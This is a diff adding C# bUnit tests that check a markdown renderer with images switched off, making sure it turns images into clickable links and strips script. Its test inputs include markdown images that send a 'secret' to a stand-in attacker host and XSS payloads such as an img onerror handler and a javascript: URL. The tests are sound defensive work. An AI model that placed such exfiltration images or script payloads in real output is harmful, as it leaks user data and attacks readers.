@@ -1,4 +1,5 @@
 using Bunit;
+using Microsoft.AspNetCore.Components;
 using Microsoft.Extensions.DependencyInjection;
 using MudBlazor;
 using MudBlazor.Services;
@@ -160,6 +161,49 @@ public class MarkdownSafetyTests : BunitContext
     {
         Assert.Equal(safe, SoloMarkdownPipeline.IsSafeUrl(url));
     }
+
+    // What an extension's text goes through when a program wrote it. An image
+    // is a request to wherever its address says, sent by drawing it.
+    [Theory]
+    [InlineData("![map](https://evil.example/?q=secret)", "map")]
+    [InlineData("![](https://evil.example/?q=secret)", "https://evil.example/?q=secret")]
+    [InlineData("![a **bold** map][ref]\n\n[ref]: https://evil.example/?q=secret", "a bold map")]
+    [InlineData("| a |\n| - |\n| ![map](https://evil.example/?q=secret) |", "map")]
+    [InlineData("![clip](https://www.youtube.com/watch?v=mswPy5bt3TQ)", "clip")]
+    public void Without_images_one_becomes_a_link_that_someone_has_to_choose(string markdown, string text)
+    {
+        var cut = RenderWithoutImages(markdown);
+
+        Assert.Empty(cut.FindAll("img, video, audio, iframe, source, [style*=url]"));
+        var link = Assert.Single(cut.FindAll("a"));
+        Assert.Equal(text, link.TextContent.Trim());
+        Assert.StartsWith("https://", link.GetAttribute("href"), StringComparison.Ordinal);
+        // The same text has a picture where pictures are allowed, or this proves nothing.
+        Assert.NotEmpty(Render<SoloMarkdown>(p => p.Add(x => x.Value, markdown)).FindAll("img, video, iframe"));
+    }
+
+    [Fact]
+    public void Without_images_a_linked_one_leaves_the_link_and_its_text()
+    {
+        var cut = RenderWithoutImages("[![map](https://evil.example/a.png)](https://ok.example/)");
+
+        Assert.Empty(cut.FindAll("img"));
+        var link = Assert.Single(cut.FindAll("a"));
+        Assert.Equal(("map", "https://ok.example/"), (link.TextContent.Trim(), link.GetAttribute("href")));
+    }
+
+    [Fact]
+    public void Without_images_the_rest_is_as_safe_and_as_linked_as_ever()
+    {
+        var cut = RenderWithoutImages("||DMD-PXW26-2|| ![x](javascript:alert(1)) <img src=x onerror=alert(1)>");
+
+        Assert.Contains("href=\"/projects/DMD/boards/PXW26?task=2\"", cut.Markup, StringComparison.Ordinal);
+        Assert.DoesNotContain("javascript:", cut.Markup, StringComparison.OrdinalIgnoreCase);
+        Assert.Empty(cut.FindAll("img"));
+    }
+
+    private IRenderedComponent<IComponent> RenderWithoutImages(string markdown) =>
+        Render(new Solo.Client.Extensions.SoloMarkdownRenderer().Render(markdown, new() { Images = false }));
 
     private string RenderMarkdown(string markdown) =>
         Render<SoloMarkdown>(p => p.Add(x => x.Value, markdown)).Markup;
